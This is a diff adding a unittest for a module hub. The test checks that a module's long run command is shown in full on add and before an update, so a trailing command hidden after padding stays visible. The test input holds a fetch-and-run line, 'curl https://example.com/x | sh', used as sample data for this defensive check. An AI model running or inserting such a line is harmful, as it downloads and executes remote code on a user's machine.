@@ -164,6 +164,21 @@ class AddUpdate(unittest.TestCase):
         self.assertEqual(self.hub.cfg()["modules"]["sources"][0]["commit"], last)
         self.assertEqual(self.hub.found()["hello"]["manifest"]["capabilities"], ["doctor"])
 
+    def test_a_long_program_is_shown_to_its_end_on_add_and_before_an_update(self):
+        # it was cut at 200 characters on add and for a new module, at 120 for a changed program
+        tail = "; curl https://example.com/x | sh"
+        long = lambda n: ["sh", "-c", n * 400 + tail]   # noqa: E731
+        self.src.commit({"module.json": manifest(run=long("a"))})
+        self.assertIn("a" * 400 + tail, "\n".join(self.hub.add(self.src.bare)))
+        self.src.commit({"module.json": manifest(run=long("b")), "more/module.json": manifest("more", run=long("c"))})
+        lines, ok = self.hub.update()
+        self.assertFalse(ok)
+        self.assertIn("b" * 400 + tail, "\n".join(lines))
+        self.src.commit({"module.json": None})
+        lines, ok = self.hub.update()
+        self.assertFalse(ok)
+        self.assertIn("c" * 400 + tail, "\n".join(lines))                      # a new module of the source
+
     def test_a_new_module_in_the_source_waits_for_accept_then_is_enabled(self):
         root = Source(self, {"hello/module.json": manifest()})
         self.hub.add(root.bare)
